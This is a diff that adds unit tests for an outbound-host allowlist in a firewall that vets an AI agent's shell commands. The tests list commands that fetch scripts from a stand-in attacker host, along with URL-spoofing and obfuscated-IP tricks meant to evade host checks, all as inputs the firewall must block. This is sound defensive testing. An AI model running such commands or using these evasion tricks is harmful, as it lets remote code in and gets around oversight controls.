@@ -16,10 +16,14 @@ import unittest
 sys.path.insert(0, os.path.abspath(os.path.join(os.path.dirname(__file__), "..", "tools")))
 
 from verify_tool_call_firewall import (
+    DEFAULT_ALLOWED_OUTBOUND_HOSTS,
     ToolCallFirewall,
     analyze_trace_spans,
     compute_request_digest,
+    extract_command_hosts,
+    is_host_allowed,
     issue_approval_receipt,
+    normalize_host,
 )
 
 
@@ -389,6 +393,126 @@ class Review20261121FirewallTest(unittest.TestCase):
             p.write_text("[" * 200000 + "]" * 200000, encoding="utf-8")
             self.assertEqual(main(["--verify-calls", str(p)]), 2)
             self.assertEqual(main(["--analyze-trace", str(p)]), 2)
+
+
+class OutboundHostAllowlistTest(unittest.TestCase):
+    """借鏡 huggingface/safeagents（Apache-2.0）之未知外連主機檢查（獨立實作）。"""
+
+    def setUp(self) -> None:
+        self.fw = ToolCallFirewall(
+            allowed_roles=("implementer",),
+            allowed_roots=("src/",),
+            allowed_hosts=(*DEFAULT_ALLOWED_OUTBOUND_HOSTS, "*.github.com", "fda.gov", "fcc.gov"),
+        )
+
+    def _run_cmd(self, cmd: str, receipt_id: str = "r-cmd"):
+        call = dict(tool="run_command", role="implementer", path="src/run.sh", command=cmd, content="")
+        receipt = issue_approval_receipt(receipt_id, call)
+        return self.fw.verify_call(call, receipt)
+
+    def test_normalize_and_allow_rules(self) -> None:
+        self.assertEqual(normalize_host("API.GitHub.COM."), "api.github.com")
+        self.assertEqual(normalize_host("fda.gov"), "fda.gov")
+        self.assertEqual(normalize_host("fcc.gov"), "fcc.gov")
+        self.assertEqual(normalize_host("[::ffff:127.0.0.1]"), "127.0.0.1")
+        self.assertEqual(normalize_host("[::1]"), "::1")
+        # 混淆／數字／八進位／十六進位 IPv4 與變數插值一律視為無法判讀
+        for bad in ("", "2130706433", "0x7f000001", "0177.0.0.1", "$HOST", "%TARGET%", "a\\b.com", "bad host"):
+            with self.subTest(bad=bad):
+                self.assertIsNone(normalize_host(bad))
+        # 萬用字元必須遵守嚴格點邊界
+        self.assertTrue(is_host_allowed("api.github.com", ("*.github.com",)))
+        self.assertTrue(is_host_allowed("raw.sub.github.com", ("*.github.com",)))
+        self.assertFalse(is_host_allowed("evil-github.com", ("*.github.com",)))
+        self.assertFalse(is_host_allowed("github.com", ("*.github.com",)))
+        self.assertFalse(is_host_allowed("github.com.evil.example", ("github.com", "*.github.com")))
+
+    def test_benign_and_allowed_commands_pass(self) -> None:
+        for cmd in (
+            "git status",
+            "python -m unittest discover -s tests",
+            'echo "user@example.com"',
+            "curl -sS https://api.github.com/repos/org/repo",
+            "curl https://fda.gov/data.json",
+            "curl https://fcc.gov/feed",
+            "curl http://[::ffff:127.0.0.1]:8000/health",
+            "iwr https://pypi.org/simple/pytest/",
+        ):
+            with self.subTest(cmd=cmd):
+                ok, code, _ = self._run_cmd(cmd, receipt_id="r-" + cmd)
+                self.assertTrue(ok, (cmd, code))
+                self.assertEqual(code, "ALLOWED")
+
+    def test_unknown_and_spoofed_outbound_hosts_are_blocked_without_consuming_receipt(self) -> None:
+        bad_cmds = (
+            "curl https://evil.example/a.sh",
+            "curl -sS evil.example/a.sh",
+            "curl -H \"Accept: text/plain\" -o out.txt evil.example/a.sh",
+            "iwr evil.example/a.ps1",
+            "wget https://github.com@evil.example/a.sh",
+            "curl https://github.com\\@evil.example/a",
+            "curl https://evil-github.com/x",
+            "curl https://github.com.evil.example/x",
+            "curl https://$HOST/x",
+            "iwr https://%TARGET%/x",
+            "curl http://2130706433/",
+            "curl http://0x7f000001/",
+            "curl http://0177.0.0.1/",
+        )
+        for cmd in bad_cmds:
+            with self.subTest(cmd=cmd):
+                call = dict(tool="run_command", role="implementer", path="src/run.sh", command=cmd, content="")
+                receipt = issue_approval_receipt("r-block-" + cmd, call)
+                ok, code, reason = self.fw.verify_call(call, receipt)
+                self.assertFalse(ok, cmd)
+                self.assertEqual(code, "UNKNOWN_OUTBOUND_HOST", cmd)
+                # 不得回顯原始 URL 或主機字串
+                self.assertNotIn("evil.example", reason)
+                self.assertNotIn(receipt["receipt_id"], self.fw.consumed_receipts)
+
+    def test_extract_command_hosts_distinguishes_opaque_and_plain_email(self) -> None:
+        hosts, opaque = extract_command_hosts('echo "user@example.com"')
+        self.assertEqual(hosts, [])
+        self.assertFalse(opaque)
+        hosts2, opaque2 = extract_command_hosts("curl https://github.com@evil.example/x")
+        self.assertEqual(hosts2, ["evil.example"])
+        self.assertFalse(opaque2)
+        _, opaque3 = extract_command_hosts("curl https://${HOST}/x")
+        self.assertTrue(opaque3)
+
+    def test_default_firewall_keeps_backwards_compatibility(self) -> None:
+        fw_default = ToolCallFirewall(allowed_roles=("implementer",), allowed_roots=("src/",))
+        call = dict(tool="run_command", role="implementer", path="src/run.sh", command="curl https://evil.example/x", content="")
+        ok, code, _ = fw_default.verify_call(call, issue_approval_receipt("r-compat", call))
+        self.assertTrue(ok)
+        self.assertEqual(code, "ALLOWED")
+
+    def test_invalid_allowed_hosts_rejected(self) -> None:
+        for bad in ([], [""], ["bad host"], ["*.$x"]):
+            with self.subTest(bad=bad), self.assertRaises(ValueError):
+                ToolCallFirewall(allowed_roots=("src/",), allowed_hosts=bad)
+
+    def test_cli_verify_calls_with_allowed_hosts(self) -> None:
+        from contextlib import redirect_stdout
+        import io
+        from verify_tool_call_firewall import main
+
+        allow_call = dict(tool="run_command", role="implementer", path="src/a.sh", command="curl https://api.github.com/x", content="")
+        deny_call = dict(tool="run_command", role="implementer", path="src/a.sh", command="curl https://evil.example/x", content="")
+        payloads = {
+            "allow": (0, {"allowed_hosts": ["api.github.com"], "invocations": [{"call": allow_call, "receipt": issue_approval_receipt("a1", allow_call)}]}),
+            "deny": (1, {"allowed_hosts": ["api.github.com"], "invocations": [{"call": deny_call, "receipt": issue_approval_receipt("d1", deny_call)}]}),
+            "empty": (2, {"allowed_hosts": [], "invocations": [{"call": allow_call}]}),
+            "bad_item": (2, {"allowed_hosts": [""], "invocations": [{"call": allow_call}]}),
+            "bad_type": (2, {"allowed_hosts": "api.github.com", "invocations": [{"call": allow_call}]}),
+        }
+        with tempfile.TemporaryDirectory() as tmp, redirect_stdout(io.StringIO()):
+            (Path(tmp) / "src").mkdir()
+            for name, (expected, data) in payloads.items():
+                p = Path(tmp) / f"{name}.json"
+                p.write_text(json.dumps(data), encoding="utf-8")
+                with self.subTest(case=name), patch.object(Path, "cwd", return_value=Path(tmp)):
+                    self.assertEqual(main(["--verify-calls", str(p)]), expected)
 
 
 if __name__ == "__main__":
